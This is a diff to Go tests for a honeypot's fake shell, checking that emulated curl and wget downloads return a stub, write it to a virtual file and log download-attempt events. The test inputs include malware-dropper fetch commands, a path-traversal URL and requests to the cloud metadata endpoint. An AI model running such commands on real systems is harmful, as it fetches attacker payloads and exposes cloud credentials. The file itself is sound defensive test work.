@@ -6,7 +6,6 @@ import (
 	"net/http"
 	"net/http/httptest"
 	"net/netip"
-	"strings"
 	"testing"
 )
 
@@ -71,35 +70,42 @@ func TestSanitizeFilename(t *testing.T) {
 	}
 }
 
-func TestParseDownloadArgs(t *testing.T) {
-	u, f := parseDownloadArgs("curl", "-s -o out.sh http://1.2.3.4/bins/x86.sh")
-	if u != "http://1.2.3.4/bins/x86.sh" || f != "x86.sh" {
-		t.Fatalf("got url=%q file=%q", u, f)
+func TestDownloadURLParsing(t *testing.T) {
+	cases := map[string]string{
+		"http://1.2.3.4/bins/x86.sh":   "x86.sh",
+		"http://1.2.3.4/a.sh?x=1":      "a.sh",
+		"http://1.2.3.4/":              "index.html",
+		"http://1.2.3.4":               "index.html",
+		"http://1.2.3.4/../../etc/pwd": "pwd",
 	}
-	u, f = parseDownloadArgs("wget", "1.2.3.4/a.sh")
-	if u != "http://1.2.3.4/a.sh" || f != "a.sh" {
-		t.Fatalf("got url=%q file=%q", u, f)
+	for in, want := range cases {
+		if got := urlFile(in); got != want {
+			t.Errorf("urlFile(%q) = %q, want %q", in, got, want)
+		}
+	}
+	if got := normalizeURL("1.2.3.4/a.sh"); got != "http://1.2.3.4/a.sh" {
+		t.Fatalf("normalizeURL: %q", got)
 	}
 }
 
-func TestRunDownloadCommandNeverEchoesRealContent(t *testing.T) {
-	t.Setenv("HONEYPOT_PAYLOAD_FETCH", "false")
-	var out bytes.Buffer
-	var stored []byte
-	var loggedType string
-	resp := runDownloadCommand(&out, "wget", "http://169.254.169.254/latest/meta-data", "203.0.113.9",
-		map[string]interface{}{"src_ip": "203.0.113.9"},
-		func(evt string, _ map[string]interface{}) { loggedType = evt },
-		func(_ string, c []byte) { stored = c })
-
-	if !bytes.Equal(stored, fakeDownloadedScript) {
-		t.Fatalf("virtual file must contain the fake stub, got %q", stored)
+func TestShellDownloadNeverEchoesRealContent(t *testing.T) {
+	sh, events := newTestShell(t, "root")
+	out := string(sh.Run("curl -s http://169.254.169.254/latest/meta-data; wget -q -O /tmp/m http://169.254.169.254/x"))
+	if out != string(fakeDownloadedScript) {
+		t.Fatalf("curl must print the stub, got %q", out)
 	}
-	if loggedType != "download_attempt" {
-		t.Fatalf("expected download_attempt event, got %q", loggedType)
+	stored, err := sh.FS.ReadFile("/tmp/m")
+	if err != nil || !bytes.Equal(stored, fakeDownloadedScript) {
+		t.Fatalf("virtual file must contain the fake stub, got %q %v", stored, err)
 	}
-	if !strings.Contains(resp, "Saving to") {
-		t.Fatalf("unexpected response %q", resp)
+	n := 0
+	for _, e := range *events {
+		if e["event_type"] == "download_attempt" {
+			n++
+		}
+	}
+	if n != 2 {
+		t.Fatalf("expected 2 download_attempt events, got %v", *events)
 	}
 }
 
